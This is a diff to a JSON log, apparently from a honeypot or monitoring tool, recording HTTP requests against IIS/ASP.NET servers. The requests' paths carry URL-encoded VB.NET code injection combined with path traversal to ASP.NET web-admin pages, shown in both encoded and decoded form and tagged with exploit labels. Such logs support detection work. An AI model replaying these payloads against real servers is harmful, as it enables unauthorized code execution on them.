@@ -17,13 +17,34 @@
     "path": "/(X(A))/:%E2%80%9D,1)%E2%80%A8%23If%20P=0%E2%80%A8End%20Sub%E2%80%A8Shared%20Sub%20New%E2%80%A8Dim%20r=HttpContext.Current.Response%E2%80%A8r.Headers(%E2%80%9CX-Marker%E2%80%9D)=%E2%80%9Cnemesiis-d02d2e7a%E2%80%9D%E2%80%A8r.End%E2%80%A8End%20Sub%E2%80%A8Sub%20R(__ctrl)%E2%80%A8%23Const%20P=1%E2%80%A8%23EndIf%E2%80%A8'/.../.../.../.../.../.../.../.../Windows/Microsoft.NET/Framework/v2.0.50727/ASP.NETWebAdminFiles/default.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..?x",
     "response_marker": "nemesiis-d02d2e7a",
     "response_status": 200,
-    "src": [
-      "65.108.137.221",
-      "217.131.77.146"
-    ],
+    "src": "65.108.137.221",
     "suspicious": [
       ".aspx"
     ],
     "ts": "2026-12-10T19:42:31.074262+00:00"
+  },
+  {
+    "src": "217.131.77.146",
+    "method": "GET",
+    "path": "/(X(A))/:%E2%80%9D,1)%E2%80%A8%23If%20P=0%E2%80%A8End%20Sub%E2%80%A8Shared%20Sub%20New%E2%80%A8Dim%20r=HttpContext.Current.Response%E2%80%A8r.Headers(%E2%80%9CX-Marker%E2%80%9D)=%E2%80%9Cnemesiis-88ddd324%E2%80%9D%E2%80%A8r.End%E2%80%A8End%20Sub%E2%80%A8Sub%20R(__ctrl)%E2%80%A8%23Const%20P=1%E2%80%A8%23EndIf%E2%80%A8'/.../.../.../.../.../.../.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15920.100_none_e62aa92153a1f37b/default.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..?x",
+    "decoded_path": "/(X(A))/:\u201d,1)\u2028#If P=0\u2028End Sub\u2028Shared Sub New\u2028Dim r=HttpContext.Current.Response\u2028r.Headers(\u201cX-Marker\u201d)=\u201cnemesiis-88ddd324\u201d\u2028r.End\u2028End Sub\u2028Sub R(__ctrl)\u2028#Const P=1\u2028#EndIf\u2028'/.../.../.../.../.../.../.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15920.100_none_e62aa92153a1f37b/default.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..?x",
+    "headers": {
+      "Accept-Encoding": "identity",
+      "Host": "45.154.99.220",
+      "Connection": "close",
+      "User-Agent": "nemesiis-check/1.0 (authorized-assessment)"
+    },
+    "body_len": 0,
+    "body_preview": "",
+    "suspicious": [
+      ".aspx"
+    ],
+    "nemesiis_likely": true,
+    "iis2bleed_likely": false,
+    "cve_2026_105519_likely": false,
+    "exploit_type": "nemesiis",
+    "response_status": 200,
+    "response_marker": "nemesiis-88ddd324",
+    "ts": "2026-12-10T19:30:02.998390+00:00"
   }
 ]
